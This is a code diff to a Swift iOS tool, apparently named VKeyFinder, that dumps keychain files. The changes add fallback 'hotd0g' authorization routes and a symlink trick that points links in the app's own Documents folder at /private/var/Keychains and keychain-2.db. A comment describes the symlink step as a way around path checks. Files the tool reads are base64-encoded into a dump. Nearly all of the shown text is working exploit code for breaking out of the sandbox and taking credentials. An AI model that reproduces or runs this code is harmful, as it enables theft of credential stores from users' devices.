@@ -85,7 +85,7 @@ final class VKeyDumper: @unchecked Sendable {
         let device = Self.makeDeviceInfo()
         let rootObj: [String: Any] = [
             "tool": "VKeyFinder keyfile dump",
-            "version": "1.2.0",
+            "version": "1.2.1",
             "generatedAt": ISO8601DateFormatter().string(from: Date()),
             "note": "base64 is raw file content read read-only via hotd0g; parse NSKeyedArchiver plist and SQLite offline. systemKeychainProbe records hotd0g directory/file grants; a successful raw keychain-2.db read still contains class-key wrapped data.",
             "device": device,
@@ -159,7 +159,28 @@ final class VKeyDumper: @unchecked Sendable {
 
         for dir in Self.keychainDirectories {
             let grant = Self.dict(hd_photos_grant(dir))
-            let listing = Self.dict(hd_list(dir))
+            var listing = Self.dict(hd_list(dir))
+            if !grant.kdBool("ok") {
+                // 试另外两条 hotd0g 授权路线：通用路径 bookmark 与 LocalStorage fid=inode。
+                let generic = Self.dict(hd_grant(dir))
+                let fid = Self.dict(hd_fid_grant(dir))
+                checks.append([
+                    "type": "alternate-grant",
+                    "path": dir,
+                    "genericOK": generic.kdBool("ok"),
+                    "genericStage": generic.kdString("stage"),
+                    "genericError": generic.kdString("error"),
+                    "genericResolvedPath": generic.kdString("resolvedPath"),
+                    "fidOK": fid.kdBool("ok"),
+                    "fidStage": fid.kdString("stage"),
+                    "fidError": fid.kdString("detail"),
+                    "fidResolvedPath": fid.kdString("resolved")
+                ])
+                log("dumper: [Keychain] alternate \(dir) generic=\(generic.kdBool("ok"))/\(generic.kdString("stage")) fid=\(fid.kdBool("ok"))/\(fid.kdString("stage"))")
+                if generic.kdBool("ok") || fid.kdBool("ok") {
+                    listing = Self.dict(hd_list(dir))
+                }
+            }
             let entries = Self.entryList(listing)
             let entryRecords: [[String: Any]] = entries.prefix(120).map { e in
                 [
@@ -201,10 +222,20 @@ final class VKeyDumper: @unchecked Sendable {
             if seenPaths.contains(path) { continue }
             let grant = Self.dict(hd_photos_grant(path))
             let status = Self.dict(hd_status(path))
+            var generic: Dict = [:]
+            var fid: Dict = [:]
+            if !grant.kdBool("ok") {
+                generic = Self.dict(hd_grant(path))
+                if path.hasSuffix("/keychain-2.db") {
+                    fid = Self.dict(hd_fid_grant(path))
+                }
+            }
             let before = files.count
             guard used < budget else { break }
-            addFile(path: path, sizeHint: status.kdUInt64("size"), source: "SystemKeychainDirect")
-            checks.append([
+            if grant.kdBool("ok") || generic.kdBool("ok") || fid.kdBool("ok") {
+                addFile(path: path, sizeHint: status.kdUInt64("size"), source: "SystemKeychainDirect")
+            }
+            var record: [String: Any] = [
                 "type": "file",
                 "path": path,
                 "grantOK": grant.kdBool("ok"),
@@ -214,10 +245,112 @@ final class VKeyDumper: @unchecked Sendable {
                 "statusErrno": status.hdInt("errnoValue"),
                 "size": status.kdUInt64("size"),
                 "readOK": files.count > before
-            ])
-            log("dumper: [Keychain] file=\(path) grant=\(grant.kdBool("ok")) status=\(status.kdBool("ok")) read=\(files.count > before)")
+            ]
+            if !generic.isEmpty {
+                record["genericOK"] = generic.kdBool("ok")
+                record["genericStage"] = generic.kdString("stage")
+                record["genericError"] = generic.kdString("error")
+            }
+            if !fid.isEmpty {
+                record["fidOK"] = fid.kdBool("ok")
+                record["fidStage"] = fid.kdString("stage")
+                record["fidError"] = fid.kdString("detail")
+            }
+            checks.append(record)
+            log("dumper: [Keychain] file=\(path) grant=\(grant.kdBool("ok")) status=\(status.kdBool("ok")) generic=\(generic.kdBool("ok")) fid=\(fid.kdBool("ok")) read=\(files.count > before)")
         }
 
+        // 额外测试路径检查绕过：在允许根（本 App Documents）下建立指向系统 Keychain 的符号链接。
+        let symlink = probeKeychainSymlinks()
+        files.append(contentsOf: symlink.files)
+        checks.append(contentsOf: symlink.checks)
+        return (files, checks)
+    }
+
+    /// 在 App 自己的 Documents（位于 /private/var/mobile/Containers 下）创建符号链接，
+    /// 再把符号链接路径交给 hotd0g，观察 PhotosFileProvider 与 bookmark 能否跟随到系统 Keychain。
+    private func probeKeychainSymlinks() -> (files: [[String: Any]], checks: [[String: Any]]) {
+        var files: [[String: Any]] = []
+        var checks: [[String: Any]] = []
+        let docs = FileManager.default.urls(for: .documentDirectory, in: .userDomainMask)[0]
+        let links: [(String, String, Bool)] = [
+            ("VKeyFinder-kc-dir-link", "/private/var/Keychains", true),
+            ("VKeyFinder-kc-mobile-link", "/private/var/mobile/Library/Keychains", true),
+            ("VKeyFinder-kc-db-link", "/private/var/Keychains/keychain-2.db", false)
+        ]
+
+        func capture(path: String, source: String, target: String, name: String) {
+            guard let data = readUpTo(path: path, maxBytes: maxFileBytes), !data.isEmpty else { return }
+            files.append([
+                "path": path,
+                "target": target,
+                "relativePath": name,
+                "name": name,
+                "size": data.count,
+                "sha256": Self.hex(Data(SHA256.hash(data: data))),
+                "container": "SystemKeychain",
+                "source": source,
+                "base64": data.base64EncodedString()
+            ])
+            log("dumper: [KeychainSymlink] 已读取 \(path) -> \(target) \(data.count) B")
+        }
+
+        for (name, target, isDir) in links {
+            let linkPath = docs.appendingPathComponent(name).path
+            try? FileManager.default.removeItem(atPath: linkPath)
+            do {
+                try FileManager.default.createSymbolicLink(atPath: linkPath, withDestinationPath: target)
+            } catch {
+                checks.append([
+                    "type": "symlink",
+                    "path": target,
+                    "linkPath": linkPath,
+                    "created": false,
+                    "createError": error.localizedDescription
+                ])
+                continue
+            }
+
+            let photo = Self.dict(hd_photos_grant(linkPath))
+            let generic = Self.dict(hd_grant(linkPath))
+            let fid = Self.dict(hd_fid_grant(linkPath))
+            let listing = Self.dict(hd_list(linkPath))
+            let entries = Self.entryList(listing)
+            var record: [String: Any] = [
+                "type": "symlink",
+                "path": target,
+                "linkPath": linkPath,
+                "created": true,
+                "photoGrantOK": photo.kdBool("ok"),
+                "photoGrantState": photo.kdString("state"),
+                "photoGrantError": photo.kdString("error"),
+                "genericOK": generic.kdBool("ok"),
+                "genericStage": generic.kdString("stage"),
+                "genericError": generic.kdString("error"),
+                "fidOK": fid.kdBool("ok"),
+                "fidStage": fid.kdString("stage"),
+                "fidError": fid.kdString("detail"),
+                "listOK": listing.kdBool("ok"),
+                "listErrno": listing.hdInt("errnoValue"),
+                "entryCount": entries.count
+            ]
+            log("dumper: [KeychainSymlink] \(target) photo=\(photo.kdBool("ok"))/\(photo.kdString("error")) generic=\(generic.kdBool("ok"))/\(generic.kdString("stage")) fid=\(fid.kdBool("ok"))/\(fid.kdString("stage")) list=\(listing.kdBool("ok")) entries=\(entries.count)")
+
+            if isDir {
+                let names = entries.map { $0.kdString("name") }.filter {
+                    let l = $0.lowercased()
+                    return l.contains("keychain") || l.hasSuffix(".db") || l.hasSuffix(".db-wal") || l.hasSuffix(".db-shm")
+                }
+                record["entries"] = entries.prefix(60).map { ["name": $0.kdString("name"), "isDir": $0.kdBool("isDir"), "size": $0.kdUInt64("size")] }
+                for n in names {
+                    capture(path: linkPath + "/" + n, source: "SystemKeychainSymlinkDir", target: target + "/" + n, name: n)
+                }
+            } else {
+                capture(path: linkPath, source: "SystemKeychainSymlinkFile", target: target, name: name)
+            }
+            checks.append(record)
+            try? FileManager.default.removeItem(atPath: linkPath)
+        }
         return (files, checks)
     }
 
